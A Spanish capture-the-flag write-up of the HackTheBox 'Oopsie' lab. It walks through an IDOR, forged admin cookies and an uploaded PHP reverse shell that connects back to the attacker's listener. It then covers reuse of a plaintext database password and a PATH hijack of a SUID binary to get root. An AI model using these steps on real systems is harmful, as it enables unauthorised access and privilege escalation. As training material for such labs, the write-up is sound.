@@ -1,0 +1,458 @@
+---
+titulo: "Oopsie"
+plataforma: HackTheBox
+dificultad: Muy fácil
+so: Linux
+fecha: 2026-12-21
+tecnicas:
+  - Escaneo de puertos
+  - IDOR
+  - Manipulación de cookies
+  - Fuerza bruta de directorios
+  - Subida de archivos
+  - Shell inversa
+  - Reutilización de contraseñas
+  - SUID
+  - Secuestro del PATH
+resumen: "Máquina Linux con una web que identifica a cada usuario solo por dos cookies. Un IDOR revela el ID del administrador, las cookies falsificadas abren la subida de archivos y una shell PHP da acceso. Una contraseña reutilizada lleva a robert, y un binario SUID que llama a cat sin ruta completa, a root."
+serie:
+  nombre: Starting Point
+  tier: 2
+borrador: false
+---
+
+Máquina del Tier 2 de Starting Point. Las preguntas guiadas (tasks) de HackTheBox aparecen plegadas en la
+sección donde se responden: intenta contestarlas antes de abrirlas.
+
+<Ruta
+  titulo="Camino seguido en Oopsie, de la conexión a la flag de root"
+  pasos={[
+    { titulo: 'nmap + Burp', detalle: 'SSH y una web; el Site map de Burp descubre /cdn-cgi/login' },
+    { titulo: 'IDOR + cookies', detalle: 'Login de invitado, ID del admin y cookies role/user falsificadas' },
+    { titulo: 'Subida de PHP', detalle: 'Shell inversa desde /uploads como www-data' },
+    { titulo: 'db.php → su robert', detalle: 'La contraseña de la base de datos es también la de robert' },
+    { titulo: 'SUID + PATH', detalle: 'bugtracker corre como root y llama a cat sin ruta: un cat falso da root', meta: true },
+  ]}
+/>
+
+> La IP `10.129.95.191` es la que tenía la máquina en mi sesión; a ti te saldrá otra. También uso mi IP de
+> VPN `10.10.15.236`: la tuya será distinta.
+
+<Pista titulo="Tarea 1 · ¿Con qué tipo de herramienta se puede interceptar el tráfico web?">
+  **proxy**. Burp Suite, que uso más abajo, es un proxy de interceptación: se pone entre el navegador y el
+  servidor, y deja ver y modificar cada petición antes de que llegue.
+</Pista>
+
+## Reconocimiento
+
+Primero compruebo que la máquina responde:
+
+<Cmd c="ping 10.129.95.191" notas={{ "10.129.95.191": "IP de la máquina objetivo." }} />
+
+```text
+64 bytes from 10.129.95.191: icmp_seq=1 ttl=63 time=7.91 ms
+64 bytes from 10.129.95.191: icmp_seq=2 ttl=63 time=7.39 ms
+```
+
+El `ttl=63` ya apunta a Linux: los sistemas Linux suelen enviar sus paquetes con un TTL inicial de 64, y
+el salto de la VPN le resta uno (Windows suele empezar en 128).
+
+Después busco los puertos abiertos, qué servicio y versión hay detrás de cada uno, y paso los scripts por
+defecto de nmap:
+
+<Cmd c="nmap -sCV 10.129.95.191" notas={{ "10.129.95.191": "IP de la máquina objetivo." }} />
+
+```text
+Not shown: 998 closed tcp ports (conn-refused)
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 7.6p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0)
+80/tcp open  http    Apache httpd 2.4.29 ((Ubuntu))
+|_http-server-header: Apache/2.4.29 (Ubuntu)
+|_http-title: Welcome
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+```
+
+Dos puertos: **SSH** (22) y una web **Apache** (80). Sin credenciales, SSH no da juego, así que la
+superficie de ataque es la web.
+
+## Enumeración
+
+### La web y el Site map de Burp
+
+La web es la página de una empresa de coches, «MegaCorp Automotive», con un menú (Services, About,
+Contact) y ningún enlace a un inicio de sesión.
+
+Antes de lanzar fuerza bruta, navego por ella a través de **Burp Suite**: en Firefox activo el perfil de
+Burp en FoxyProxy, dejo *Proxy → Intercept* en *off* (si no, cada petición se queda parada esperando) y
+recargo la página. En **Target → Site map**, Burp ha anotado todo lo que ha pedido el navegador:
+
+```text
+GET  /                          200
+GET  /css/new.css               200
+GET  /js/index.js               200
+GET  /themes/theme.css          200
+GET  /cdn-cgi/login/script.js       (en gris)
+GET  /js/min.js                     (en gris)
+```
+
+Las entradas en gris son rutas que Burp ha descubierto leyendo el HTML, pero que el navegador no ha
+llegado a pedir. Una de ellas no pinta nada en una web de coches: **`/cdn-cgi/login/`**. La ruta estaba
+en el código de la página, aunque no se enseñara en el menú.
+
+<Pista titulo="Tarea 2 · ¿Cuál es la ruta del directorio del servidor web que devuelve una página de inicio de sesión?">
+  **/cdn-cgi/login**.
+</Pista>
+
+### Entrar como invitado
+
+`http://10.129.95.191/cdn-cgi/login/` es un formulario de usuario y contraseña, pero debajo tiene un
+enlace **«Login as Guest»** que entra sin credenciales. Dentro hay un panel («Repair Management System»)
+con un menú: Account, Branding, Clients y Uploads.
+
+### IDOR: el ID del administrador
+
+La sección *Account* muestra los datos del usuario, y el usuario se elige con un número en la URL:
+
+```text
+http://10.129.95.191/cdn-cgi/login/admin.php?content=accounts&id=2
+```
+
+```text
+Access ID   Name    Email
+2233        guest   guest@megacorp.com
+```
+
+Si el invitado es el 2, el primer usuario creado (normalmente el administrador) será el 1. Cambio `id=2`
+por `id=1`:
+
+```text
+Access ID   Name    Email
+34322       admin   admin@megacorp.com
+```
+
+La web me enseña los datos de otro usuario sin comprobar si tengo permiso para verlos. Eso es un **IDOR**
+(*Insecure Direct Object Reference*): la aplicación confía en un identificador que controla el usuario.
+
+<Pista titulo="Tarea 4 · ¿Cuál es el Access ID del usuario admin?">
+  **34322**.
+</Pista>
+
+### Las cookies deciden quién eres
+
+La sección *Uploads* no deja entrar al invitado: hace falta ser administrador. Para saber cómo distingue
+la web a un usuario de otro en cada petición, miro las cookies (F12, *Storage*, *Cookies*):
+
+```text
+Name   Value
+role   guest
+user   2233
+```
+
+`user` es mi Access ID de invitado y `role`, mi rol. La web decide quién soy **solo** con dos cookies que
+guarda mi navegador y que puedo editar; no hay ninguna sesión en el servidor que lo compruebe. Les pongo
+los valores del administrador (doble clic en la columna *Value*):
+
+```text
+Name   Value
+role   admin
+user   34322
+```
+
+Entro en *Uploads* desde el menú y ahora sí aparece un formulario, «Branding Image Uploads», con un campo
+*Brand Name* y un botón para subir un archivo.
+
+<Pista titulo="Tarea 3 · ¿Qué se puede modificar en Firefox para acceder a la página de subida?">
+  **cookie**.
+</Pista>
+
+### ¿Dónde acaban los archivos subidos?
+
+Para ejecutar lo que suba, necesito saber en qué carpeta queda, y la web no lo dice. Aquí sí uso fuerza
+bruta de directorios, con el diccionario `common.txt` de SecLists:
+
+<Cmd
+  c="gobuster dir -u http://10.129.95.191/ -w /usr/share/seclists/Discovery/Web-Content/common.txt"
+  notas={{
+    "http://10.129.95.191/": "Raíz de la web de la máquina objetivo.",
+    "/usr/share/seclists/Discovery/Web-Content/common.txt": "Diccionario pequeño de SecLists, bueno para un primer barrido.",
+  }}
+/>
+
+```text
+/.hta                 (Status: 403) [Size: 278]
+/.htaccess            (Status: 403) [Size: 278]
+/.htpasswd            (Status: 403) [Size: 278]
+/css                  (Status: 301) [Size: 312] [--> http://10.129.95.191/css/]
+/fonts                (Status: 301) [Size: 314] [--> http://10.129.95.191/fonts/]
+/images               (Status: 301) [Size: 315] [--> http://10.129.95.191/images/]
+/index.php            (Status: 200) [Size: 10932]
+/js                   (Status: 301) [Size: 311] [--> http://10.129.95.191/js/]
+/server-status        (Status: 403) [Size: 278]
+/themes               (Status: 301) [Size: 315] [--> http://10.129.95.191/themes/]
+/uploads              (Status: 301) [Size: 316] [--> http://10.129.95.191/uploads/]
+```
+
+**`/uploads`** es la candidata (el 301 solo redirige a la misma ruta con barra final). Los 403 son
+ficheros de Apache que existen pero están protegidos.
+
+<Pista titulo="Tarea 5 · Al subir un archivo, ¿en qué directorio del servidor aparece?">
+  **/uploads**.
+</Pista>
+
+## Acceso inicial
+
+### Una shell inversa en PHP
+
+La web está hecha en PHP (`admin.php`), así que subo un PHP que, al abrirlo, se conecte a mi máquina y me
+dé una shell. Pwnbox trae una preparada en `/usr/share/webshells/php/`. La copio a mi carpeta personal para
+no tocar el original:
+
+<Cmd
+  c="cp /usr/share/webshells/php/php-reverse-shell.php ~/shell.php"
+  notas={{
+    "/usr/share/webshells/php/php-reverse-shell.php": "Shell inversa en PHP que trae Pwnbox.",
+    "~/shell.php": "Copia en mi carpeta personal, que es la que edito y subo.",
+  }}
+/>
+
+En la copia cambio las dos líneas marcadas con `// CHANGE THIS`: la IP y el puerto a los que se tiene
+que conectar la víctima, es decir, **los míos**:
+
+```php
+$ip = '10.10.15.236';  // CHANGE THIS
+$port = 1234;       // CHANGE THIS
+```
+
+En otra terminal dejo netcat escuchando en ese puerto:
+
+<Cmd c="nc -lvnp 1234" notas={{ "1234": "Puerto que puse en la shell PHP." }} />
+
+Subo `shell.php` desde el formulario de *Uploads* (con las cookies de administrador) y abro
+`http://10.129.95.191/uploads/shell.php` en el navegador. La página se queda cargando y netcat recibe la
+conexión:
+
+```text
+Listening on 0.0.0.0 1234
+Connection received on 10.129.95.191 48010
+Linux oopsie 4.15.0-76-generic #86-Ubuntu SMP Fri Jan 17 17:24:28 UTC 2020 x86_64 x86_64 x86_64 GNU/Linux
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+/bin/sh: 0: can't access tty; job control turned off
+$
+```
+
+Soy **www-data**, el usuario con el que corre Apache.
+
+### Mejorar la shell
+
+Esta shell no tiene terminal (TTY): no hay tabulador ni historial, y programas como `su` no pueden pedir
+la contraseña. Python crea una pseudoterminal y lanza bash dentro:
+
+<Cmd
+  c={`python3 -c 'import pty;pty.spawn("/bin/bash")'`}
+  notas={{ "import pty;pty.spawn(\"/bin/bash\")": "Abre /bin/bash dentro de una pseudoterminal (módulo pty)." }}
+/>
+
+```text
+www-data@oopsie:/$
+```
+
+### La flag de usuario
+
+Solo hay un usuario humano:
+
+<Cmd c="ls -la /home/robert" notas={{ "/home/robert": "Directorio personal del único usuario de /home." }} />
+
+```text
+lrwxrwxrwx 1 robert robert    9 Jan 25  2020 .bash_history -> /dev/null
+-rw-r--r-- 1 robert robert  220 Apr  4  2018 .bash_logout
+-rw-r--r-- 1 robert robert 3771 Apr  4  2018 .bashrc
+drwx------ 3 robert robert 4096 Jul 28  2021 .gnupg
+-rw-r--r-- 1 robert robert  807 Apr  4  2018 .profile
+-rw-r--r-- 1 robert robert   33 Feb 25  2020 user.txt
+```
+
+`user.txt` tiene permisos `-rw-r--r--`: la última `r` es para «otros», así que www-data también puede
+leerlo. El historial de robert apunta a `/dev/null`, así que por ahí no hay contraseñas. La flag no se
+publica: la tienes que conseguir tú.
+
+<Pista titulo="Flag de usuario · Envía la flag que está en el directorio personal del usuario robert">
+  Está en `/home/robert/user.txt`.
+</Pista>
+
+## Escalada de privilegios
+
+### De www-data a robert
+
+Las aplicaciones web suelen guardar en su código la contraseña de la base de datos. Apache sirve desde
+`/var/www/html`, y miro la carpeta del login:
+
+<Cmd c="ls -la /var/www/html/cdn-cgi/login" notas={{ "/var/www/html/cdn-cgi/login": "Carpeta del panel en el disco." }} />
+
+```text
+-rw-r--r-- 1 root root 6361 Apr 15  2021 admin.php
+-rw-r--r-- 1 root root   80 Jan 24  2020 db.php
+-rw-r--r-- 1 root root 5349 Apr 15  2021 index.php
+-rw-r--r-- 1 root root    0 Jan 24  2020 script.js
+```
+
+`db.php` pesa 80 bytes: casi seguro, una sola línea de conexión a la base de datos (y `script.js`, la ruta
+que delató el login, está vacío).
+
+<Cmd c="cat /var/www/html/cdn-cgi/login/db.php" notas={{ "/var/www/html/cdn-cgi/login/db.php": "Fichero de conexión a la base de datos." }} />
+
+```php
+<?php
+$conn = mysqli_connect('localhost','robert','M3g4C0rpUs3r!','garage');
+?>
+```
+
+La web se conecta a MySQL como `robert` con la contraseña `M3g4C0rpUs3r!`. El usuario de la base de datos
+se llama igual que el del sistema, y la gente reutiliza contraseñas:
+
+<Cmd c="su robert" notas={{ "robert": "Usuario del sistema con el mismo nombre que el de la base de datos." }} />
+
+```text
+Password:
+robert@oopsie:/$
+```
+
+Funciona: soy **robert**.
+
+<Pista titulo="Tarea 6 · ¿Qué fichero contiene la contraseña que se comparte con el usuario robert?">
+  **db.php**.
+</Pista>
+
+### Un grupo poco habitual
+
+Primero compruebo si robert tiene permisos de sudo:
+
+<Cmd c="sudo -l" />
+
+```text
+Sorry, user robert may not run sudo on oopsie.
+```
+
+Nada por ahí. Miro a qué grupos pertenece:
+
+<Cmd c="id" />
+
+```text
+uid=1000(robert) gid=1000(robert) groups=1000(robert),1001(bugtracker)
+```
+
+`bugtracker` no es un grupo que venga con Ubuntu: alguien lo creó para dar acceso a algo. Busco en todo el
+disco los ficheros de ese grupo:
+
+<Cmd c="find / -group bugtracker 2>/dev/null" notas={{ "/": "Busca en todo el sistema de ficheros.", "bugtracker": "Grupo cuyos ficheros se buscan." }} />
+
+```text
+/usr/bin/bugtracker
+```
+
+<Pista titulo="Tarea 7 · ¿Qué ejecutable se usa con la opción «-group bugtracker» para encontrar todos los ficheros del grupo bugtracker?">
+  **find**.
+</Pista>
+
+<Cmd c="ls -la /usr/bin/bugtracker" notas={{ "/usr/bin/bugtracker": "Único fichero del grupo bugtracker." }} />
+
+```text
+-rwsr-xr-- 1 root bugtracker 8792 Jan 25  2020 /usr/bin/bugtracker
+```
+
+- El propietario es `root` y sus permisos son `rws`: esa `s` en lugar de la `x` es el bit **SUID**. Quien
+  ejecute el programa lo hace con los permisos de su propietario, es decir, de root.
+- El grupo `bugtracker` tiene `r-x`: robert puede ejecutarlo.
+- «Otros» solo tiene `r--`: por eso hacía falta pasar de www-data a robert.
+
+<Pista titulo="Tarea 8 · Sea cual sea el usuario que ejecuta bugtracker, ¿con los privilegios de qué usuario se ejecuta?">
+  **root**.
+</Pista>
+
+<Pista titulo="Tarea 9 · ¿Qué significa SUID?">
+  **Set owner User ID**.
+</Pista>
+
+### Qué hace bugtracker
+
+El programa pide un ID de error y muestra un informe. Con el `1` enseña un texto; con un ID que no existe,
+el error lo delata:
+
+```text
+------------------
+: EV Bug Tracker :
+------------------
+
+Provide Bug ID: 99
+---------------
+
+cat: /root/reports/99: No such file or directory
+```
+
+Por dentro ejecuta `cat /root/reports/<ID>`, como root. Y llama a **`cat`**, no a `/bin/cat`. Cuando un
+comando no lleva ruta, el shell lo busca en las carpetas de la variable `PATH`, en orden, y usa el primero
+que encuentra:
+
+<Cmd c="echo $PATH" notas={{ "$PATH": "Lista de carpetas, separadas por dos puntos, donde se buscan los comandos." }} />
+
+```text
+/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:/usr/games:/usr/local/games
+```
+
+<Pista titulo="Tarea 10 · ¿Cómo se llama el ejecutable al que se llama de forma insegura?">
+  **cat**.
+</Pista>
+
+### Un cat falso
+
+El `PATH` lo controla quien ejecuta el programa. Si creo en `/tmp` (donde cualquiera puede escribir) un
+fichero llamado `cat` que lance una shell, y pongo `/tmp` delante de todo en el `PATH`, bugtracker usará
+mi `cat`, y como corre como root, la shell también.
+
+<Cmd c="cd /tmp" notas={{ "/tmp": "Directorio en el que cualquier usuario puede escribir." }} />
+
+<Cmd c={`echo "/bin/sh" > cat`} notas={{ "\"/bin/sh\"": "Contenido del cat falso: lanzar una shell.", "cat": "Nombre del fichero: el del comando que llama bugtracker." }} />
+
+<Cmd c="chmod +x cat" notas={{ "+x": "Añade el permiso de ejecución.", "cat": "El cat falso." }} />
+
+<Cmd c="export PATH=/tmp:$PATH" notas={{ "PATH=/tmp:$PATH": "Pone /tmp delante del PATH que ya había." }} />
+
+Ahora lanzo `bugtracker`, escribo cualquier ID y compruebo quién soy:
+
+```text
+Provide Bug ID: 99
+---------------
+
+# whoami
+root
+```
+
+Soy **root**.
+
+### La flag de root
+
+La flag está en el directorio personal de root, `/root`. Ojo: en esta terminal `cat` sigue siendo el
+falso, así que `cat root.txt` solo abre otra shell. Hay que usar el de verdad con su ruta completa:
+
+```text
+# /bin/cat /root/root.txt
+```
+
+<Pista titulo="Flag de root · Envía la flag que está en el directorio personal de root">
+  Está en `/root/root.txt`.
+</Pista>
+
+## Lecciones aprendidas
+
+- **Qué fallé:** en la shell PHP puse primero la IP de la víctima en lugar de la mía (en una shell inversa,
+  la víctima llama al atacante). Al editar las cookies cambié el nombre en vez del valor, y el navegador
+  creó una cookie nueva. Al crear el cat falso lo llamé con otro nombre, lo dejé vacío y usé `chmod` sin
+  `+x`. Y al final olvidé que `cat` ya era mi shell y escribí `cat root.txt`.
+- **Lo que enseña la máquina:** que la web confíe en datos que controla el cliente (un `id` en la URL,
+  unas cookies sin firmar) basta para hacerse administrador. Después, los fallos se encadenan: una subida
+  de archivos sin filtrar, una contraseña en texto plano y reutilizada, y un binario SUID que llama a otro
+  programa sin ruta completa.
+- **Qué haré la próxima vez:** mirar el código fuente y el Site map de Burp antes de lanzar fuerza bruta,
+  revisar las cookies en cuanto entre en una aplicación, comprobar `id` y buscar SUID y grupos raros al
+  cambiar de usuario, y usar rutas completas (`/bin/cat`) después de tocar el `PATH`.
+
+{/* Redactado por Claude a partir de tus apuntes; revisa sobre todo las frases de "Lecciones aprendidas". */}
